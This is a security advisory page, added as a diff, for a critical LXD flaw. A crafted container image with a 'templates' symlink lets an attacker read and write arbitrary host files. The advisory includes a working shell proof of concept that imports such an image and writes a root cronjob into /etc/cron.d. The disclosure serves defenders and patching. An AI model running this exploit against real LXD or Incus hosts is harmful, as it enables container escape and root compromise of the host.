@@ -1,0 +1,126 @@
+---
+id: "ghsa-jpf8-86f3-wp38"
+title: "GHSA-jpf8-86f3-wp38: LXD has arbitrary file read+write on host via templates/ symlink in malicious image"
+aliases:
+  - "GHSA-jpf8-86f3-wp38"
+order: 79738893
+ghsa:
+  id: "GHSA-jpf8-86f3-wp38"
+  severity: "CRITICAL"
+  published: "2026-11-06T18:53:57Z"
+  modified: "2026-11-06T18:53:57Z"
+  ecosystems:
+    - "Go"
+  packages:
+    - "github.com/canonical/lxd"
+  cwes:
+    - "CWE-73"
+---
+
+# GHSA-jpf8-86f3-wp38: LXD has arbitrary file read+write on host via templates/ symlink in malicious image
+
+| Field | Value |
+| --- | --- |
+| Advisory | GHSA-jpf8-86f3-wp38 |
+| GitHub severity | CRITICAL |
+| CVSS_V3 | `CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H` |
+| Weaknesses | [CWE-73](https://cwe.mitre.org/data/definitions/73.html) |
+| Published | 2026-11-06T18:53:57Z |
+| Modified | 2026-11-06T18:53:57Z |
+| Reviewed by GitHub | 2026-11-06T18:53:57Z |
+| Published by NVD | null |
+| GitHub reviewed | true |
+| OSV schema | 1.4.0 |
+
+## Affected packages
+
+Ranges list OSV events: a version is affected from each "introduced" version up to (not including) the next "fixed" version, or through "last_affected".
+
+| Ecosystem | Package | Affected ranges | Last known affected |
+| --- | --- | --- | --- |
+| Go | github.com/canonical/lxd | introduced 0, fixed 0.0.0-20260203144152-d1c8ba15d160 |  |
+
+## Details
+
+Reported from https://github.com/lxc/incus/security/advisories/GHSA-vxp5-584q-c479
+
+##### Summary
+
+A specially crafted image can be used to read or create/write arbitrary
+files on the host; possibly leading to arbitrary command execution.
+
+
+##### Details
+
+For container images, `internal/server/storage/utils.go` calls
+`archive.Unpack(imageFile, destPath, ...)`. The tar extraction path in
+`shared/archive/archive.go` excludes device nodes, but it does not
+reject a top-level `templates` symlink.
+
+In practice, this allows a malicious actor to access an arbitrary
+directory and edit arbitrary files in it.
+
+
+##### PoC
+
+Below, we map the templates directory to `/etc/cron.d` on the host, but
+it can be mapped anywhere. We then create a cronjob to run `id` as root.
+
+```
+#!/bin/sh
+set -eu
+
+tmpdir=$(mktemp -d)
+cleanup() {
+    rm -rf "${tmpdir}"
+}
+trap cleanup EXIT INT QUIT TERM HUP
+
+mkdir -p "${tmpdir}/img/rootfs"
+ln -s /etc/cron.d "${tmpdir}/img/templates"
+cat<<__EOF__>"${tmpdir}/img/metadata.yaml"
+architecture: x86_64
+creation_date: 1
+properties:
+  description: PoC templates symlink host afrw
+__EOF__
+
+cd "${tmpdir}/img"
+tar --owner=0 --group=0 -f- -c * >../afrw-image-templates-symlink.tar
+incus image import ../afrw-image-templates-symlink.tar --alias afrw-image-templates-symlink
+incus init afrw-image-templates-symlink afrw-image-templates-symlink
+
+incus config template ls afrw-image-templates-symlink
+
+# read
+#incus config template show afrw-image-templates-symlink $FILENAME
+
+# write
+printf "* * * * * root sh -c 'id>/pwned'\n" | incus config template create afrw-image-templates-symlink poc-32
+#incus config template edit afrw-image-templates-symlink poc
+```
+
+##### Impact
+
+Arbitrary file read and write on the host via unsanitized symlink;
+possibly leading to command execution.
+
+## References
+
+- WEB: <https://github.com/canonical/lxd/security/advisories/GHSA-jpf8-86f3-wp38>
+- WEB: <https://github.com/lxc/incus/security/advisories/GHSA-vxp5-584q-c479>
+- ADVISORY: <https://nvd.nist.gov/vuln/detail/CVE-2026-48752>
+- WEB: <https://github.com/canonical/lxd/commit/190e2451544a60f6f924ef50a2112fb65d1923cd>
+- WEB: <https://github.com/canonical/lxd/commit/254b85c9301397e25304116b63da9154093199da>
+- WEB: <https://github.com/canonical/lxd/commit/4cd63344f8a523acf39fdc02a80fd64b2e3b584f>
+- WEB: <https://github.com/canonical/lxd/commit/734fcc4d2c8fd0332d42010e34fe856077c2f7f3>
+- WEB: <https://github.com/canonical/lxd/commit/79f3879047b94344e17750551fddc74ed7f14ff7>
+- WEB: <https://github.com/canonical/lxd/commit/8751ea69e24583996a20fb5519dcf2d89470d8e9>
+- WEB: <https://github.com/canonical/lxd/commit/8a3b8d77a0279c3a9da15f4c4aa639ef0631d805>
+- WEB: <https://github.com/canonical/lxd/commit/be6df3b49e79344ec461daadd82d80139697dc1a>
+- WEB: <https://github.com/lxc/incus/commit/cbefa31ae0da8fd96361178aed3a3c631e098fef>
+- PACKAGE: <https://github.com/canonical/lxd>
+
+## Additional data
+
+- **aliases**: (none)
